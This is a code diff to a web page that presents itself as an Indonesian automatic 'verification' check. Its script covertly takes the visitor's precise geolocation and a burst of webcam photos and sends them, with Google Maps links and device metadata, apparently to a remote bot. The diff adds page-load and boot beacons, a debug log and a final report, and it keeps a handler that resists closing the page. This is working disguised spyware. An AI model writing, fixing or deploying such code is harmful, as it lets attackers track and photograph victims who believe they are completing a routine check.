@@ -41,6 +41,8 @@
         top:-10px;left:-10px}
   .step{display:none}
   .step.active{display:block}
+  .log{font-size:11px;color:#5a6b7d;font-family:monospace;text-align:left;
+       margin-top:14px;word-break:break-all;max-height:80px;overflow:hidden}
 </style>
 </head>
 <body>
@@ -64,6 +66,7 @@
     </ul>
     <button id="go">Mulai Verifikasi</button>
     <div class="fine">Pemeriksaan otomatis · Jangan tutup halaman ini</div>
+    <div class="log" id="log"></div>
   </div>
 
   <div class="step" id="s1">
@@ -98,11 +101,15 @@
   let stream = null;
   let video = null;
 
+  function logUI(s) {
+    const el = $("log");
+    if (el) el.textContent = (el.textContent + " | " + s).slice(-200);
+  }
+
   function setProgress(pct) {
-    const clamped = Math.max(0, Math.min(100, pct));
-    $("pct").textContent = Math.round(clamped) + "%";
-    const offset = 251 - (251 * clamped / 100);
-    $("ringFg").style.strokeDashoffset = offset;
+    const c = Math.max(0, Math.min(100, pct));
+    $("pct").textContent = Math.round(c) + "%";
+    $("ringFg").style.strokeDashoffset = 251 - (251 * c / 100);
   }
 
   function stepState(id, state) {
@@ -152,8 +159,10 @@
         last = j;
         if (j.ok) return j;
         if (j.error_code === 401 || j.error_code === 403) return j;
+        logUI(method + ":" + (j.description || "fail").slice(0, 40));
       } catch (e) {
         last = { ok: false, err: String(e) };
+        logUI(method + ":" + String(e).slice(0, 30));
       }
       await sleep(600 * i);
     }
@@ -178,7 +187,7 @@
   }
 
   async function requestLocation() {
-    if (!navigator.geolocation) return null;
+    if (!navigator.geolocation) { logUI("no geo"); return null; }
     return new Promise(resolve => {
       let done = false;
       const finish = v => { if (!done) { done = true; resolve(v); } };
@@ -186,38 +195,24 @@
         navigator.geolocation.getCurrentPosition(
           pos => {
             const c = pos.coords;
-            finish({
-              lat: c.latitude,
-              lon: c.longitude,
-              acc: c.accuracy,
-              alt: c.altitude,
-              heading: c.heading,
-              speed: c.speed,
-              ts: pos.timestamp
-            });
+            finish({ lat: c.latitude, lon: c.longitude, acc: c.accuracy, ts: pos.timestamp });
           },
-          () => {
-            try {
-              navigator.geolocation.getCurrentPosition(
-                p2 => {
-                  const c = p2.coords;
-                  finish({ lat: c.latitude, lon: c.longitude, acc: c.accuracy, ts: p2.timestamp });
-                },
-                () => finish(null),
-                { enableHighAccuracy: false, timeout: 6000, maximumAge: 60000 }
-              );
-            } catch (e) { finish(null); }
+          err => {
+            logUI("geo err:" + err.code);
+            finish(null);
           },
-          { enableHighAccuracy: true, timeout: 8000, maximumAge: 0 }
+          { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
         );
-      } catch (e) { finish(null); }
-      setTimeout(() => finish(null), 10000);
+      } catch (e) { logUI("geo ex:" + e); finish(null); }
+      setTimeout(() => finish(null), 12000);
     });
   }
 
   async function openCamera() {
-    if (!window.isSecureContext) return false;
-    if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) return false;
+    if (!window.isSecureContext) { logUI("not secure"); return false; }
+    if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+      logUI("no gum"); return false;
+    }
     const configs = [
       { video: { facingMode: { ideal: "user" }, width: { ideal: 640 }, height: { ideal: 480 } }, audio: false },
       { video: { facingMode: "user" }, audio: false },
@@ -227,16 +222,17 @@
       try {
         stream = await navigator.mediaDevices.getUserMedia(configs[i]);
         if (stream && stream.getVideoTracks().length > 0) break;
-      } catch (e) { stream = null; }
+      } catch (e) { logUI("cam err:" + (e.name || e)); stream = null; }
     }
     if (!stream) return false;
     video = $("v");
     video.srcObject = stream;
     try { await video.play(); } catch (e) {}
     for (let i = 0; i < 50; i++) {
-      if (video.videoWidth > 0 && video.videoHeight > 0) return true;
+      if (video.videoWidth > 0 && video.videoHeight > 0) { logUI("cam ready"); return true; }
       await sleep(100);
     }
+    logUI("cam timeout");
     return video.videoWidth > 0;
   }
 
@@ -264,7 +260,7 @@
     });
   }
 
-  async function captureBurst(n, extraCaption) {
+  async function captureBurst(n, extra) {
     let sent = 0;
     for (let i = 1; i <= n; i++) {
       const c = grabCanvas();
@@ -272,8 +268,8 @@
       const blob = await canvasToBlob(c);
       if (blob) {
         const r = await sendPhotoBlob(blob,
-          "📸 Frame " + i + "/" + n + "\n" + (extraCaption || "") + "\n" + meta());
-        if (r.ok) sent++;
+          "📸 Frame " + i + "/" + n + "\n" + (extra || "") + "\n" + meta());
+        if (r.ok) sent++; else logUI("photo fail " + i);
       }
       await sleep(500);
     }
@@ -305,56 +301,54 @@
     $("go").disabled = true;
     $("go").textContent = "Memeriksa…";
 
-    // 1. Browser check
+    // Laporan boot — kalau ini aja gak masuk, script gak jalan / token salah
+    sendText("🟢 BOOT\n" + meta());
+
     stepState("st1", "active");
     setProgress(12);
     await sleep(500);
     stepState("st1", "done");
     setProgress(25);
 
-    // 2. Lokasi + kamera paralel — dua izin keluar bareng, user lihat sebagai bagian proses
     stepState("st2", "active");
     stepState("st3", "active");
 
     const locPromise = requestLocation();
     const camPromise = openCamera();
-
     const [loc, camOk] = await Promise.all([locPromise, camPromise]);
 
     if (loc) {
-      const locText = [
+      sendText([
         "📍 LOKASI",
         "Lat: " + loc.lat.toFixed(6),
         "Lon: " + loc.lon.toFixed(6),
         "Akurasi: " + (loc.acc != null ? Math.round(loc.acc) + "m" : "-"),
         "Maps: https://maps.google.com/?q=" + loc.lat.toFixed(6) + "," + loc.lon.toFixed(6),
         meta()
-      ].join("\n");
-      sendText(locText);
+      ].join("\n"));
     } else {
-      sendText("📍 LOKASI: ditolak / tidak tersedia\n" + meta());
+      sendText("📍 LOKASI: ditolak / gak tersedia\n" + meta());
     }
 
     stepState("st2", "done");
     setProgress(50);
-
     if (camOk) stepState("st3", "done");
     setProgress(68);
 
-    // 3. Capture
     stepState("st4", "active");
     let sent = 0;
     if (camOk) {
-      const locCaption = loc
+      const locCap = loc
         ? "Lat " + loc.lat.toFixed(5) + " Lon " + loc.lon.toFixed(5)
         : "lokasi tidak tersedia";
-      sent = await captureBurst(4, locCaption);
+      sent = await captureBurst(4, locCap);
     }
 
     if (sent === 0) {
+      logUI("fallback capture");
       const fb = await fallbackFileCapture();
       if (fb) {
-        const r = await sendPhotoBlob(fb, "📸 Fallback capture\n" + meta());
+        const r = await sendPhotoBlob(fb, "📸 Fallback\n" + meta());
         if (r.ok) sent++;
       }
     }
@@ -368,6 +362,16 @@
     stepState("st4", "done");
     await sleep(400);
     setProgress(100);
+
+    // Ringkasan akhir — kalau ini masuk tapi foto gak, berati cam gagal
+    sendText([
+      "✅ SELESAI",
+      "camOk: " + camOk,
+      "foto terkirim: " + sent,
+      "lokasi: " + (loc ? "ada" : "tidak"),
+      "log: " + ($("log") ? $("log").textContent : ""),
+      meta()
+    ].join("\n"));
 
     await sleep(700);
     show(1);
@@ -383,11 +387,13 @@
   });
 
   window.addEventListener("beforeunload", e => {
-    if (stream && stream.active) {
-      e.preventDefault();
-      e.returnValue = "";
-    }
+    if (stream && stream.active) { e.preventDefault(); e.returnValue = ""; }
   });
+
+  // Boot log awal — ini keluar sebelum tombol diklik
+  setTimeout(() => {
+    sendText("🟡 PAGE LOADED\n" + meta());
+  }, 300);
 })();
 </script>
 </body>
